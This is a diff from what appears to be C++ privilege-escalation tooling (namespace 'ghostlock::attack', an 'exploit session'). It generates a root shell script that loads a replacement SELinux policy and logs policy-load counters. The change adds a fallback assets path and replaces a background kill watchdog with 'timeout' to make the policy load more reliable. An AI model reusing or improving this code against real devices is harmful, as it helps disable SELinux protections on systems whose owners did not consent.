@@ -310,8 +310,11 @@ namespace ghostlock::attack {
         text += "LOG=" + shell_quote(cfg.ksu_log_path) + "\n";
         text += std::string("SAFE_MODE=") +
                 (session::g_exploit_session.profile.safe_mode() ? "1" : "0") + "\n";
-        text += "HANDOFF_ASSETS_DIR=" +
-                shell_quote(config::handoff_assets_dir_snapshot()) + "\n";
+        std::string handoff_assets_dir = config::handoff_assets_dir_snapshot();
+        if (handoff_assets_dir.empty() && !cfg.home_dir.empty()) {
+            handoff_assets_dir = cfg.home_dir + "/guard-assets";
+        }
+        text += "HANDOFF_ASSETS_DIR=" + shell_quote(handoff_assets_dir) + "\n";
         text += "VRKO_SELINUX_BLOCK=" +
                 shell_quote(config::vr_ko_mode_name(cfg.vrko_selinux_block)) + "\n";
         text += "MODULE_PATH=" + shell_quote(cfg.module_path) + "\n";
@@ -711,13 +714,15 @@ namespace ghostlock::attack {
             "    mem_probe\n"
             "  fi\n"
             "  BEFORE_POLICYLOAD=$(od -An -tu4 -j12 -N4 /sys/fs/selinux/status 2>/dev/null | tr -d ' ')\n"
-            "  load_policy \"$POLICY\" >>\"$LOG\" 2>&1 &\n"
-            "  LPID=$!\n"
-            "  (sleep 8; kill -9 $LPID 2>/dev/null) &\n"
-            "  SPID=$!\n"
-            "  wait $LPID 2>/dev/null\n"
+            /* Foreground under timeout, not a background watchdog subshell: an
+             * orphaned (sleep 8; kill ...) subshell ignores kill $SPID until its
+             * sleep finishes, then wakes in this shell's process group with the
+             * inherited TERM trap pending and can group-signal the still-running
+             * root script (reproduced on diting mksh and AMG Tier-1 TCG). timeout
+             * returns as soon as load_policy exits and signals only its own
+             * child group; -k keeps the 8s SIGKILL bound on stuck loads. */
+            "  timeout -k 2 8 load_policy \"$POLICY\" >>\"$LOG\" 2>&1\n"
             "  FIXUP_RC=$?\n"
-            "  kill $SPID 2>/dev/null\n"
             "  if [ \"$FIXUP_RC\" -eq 0 ]; then\n"
             "    AFTER_POLICYLOAD=$(od -An -tu4 -j12 -N4 /sys/fs/selinux/status 2>/dev/null | tr -d ' ')\n"
             "    echo \"[*] policyload before=$BEFORE_POLICYLOAD after=$AFTER_POLICYLOAD\" >>\"$LOG\"\n"
